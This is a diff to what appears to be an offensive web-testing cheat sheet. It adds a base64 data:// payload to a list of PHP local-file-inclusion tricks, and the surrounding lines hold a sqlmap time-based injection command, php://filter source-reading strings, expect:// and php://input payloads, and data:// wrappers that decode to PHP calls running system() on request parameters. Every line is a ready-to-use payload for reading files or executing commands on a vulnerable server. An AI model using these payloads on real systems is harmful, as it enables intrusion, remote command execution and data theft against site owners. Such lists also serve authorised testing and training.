@@ -274,6 +274,7 @@ sqlmap -u "http://$IP/item?id=1" --dbms=mysql --technique=T  # force time-based<
 ?page=php://filter/convert.base64-encode/resource=index.php    # read source
 ?page=php://filter/read=string.rot13/resource=index.php
 ?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+&c=id   # data:// RCE
+?page=data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 ?page=expect://id                              # if expect module loaded (RCE)
 ?page=php://input   (POST body: <?php system('id'); ?>)   # RCE if allow_url_include=On
 
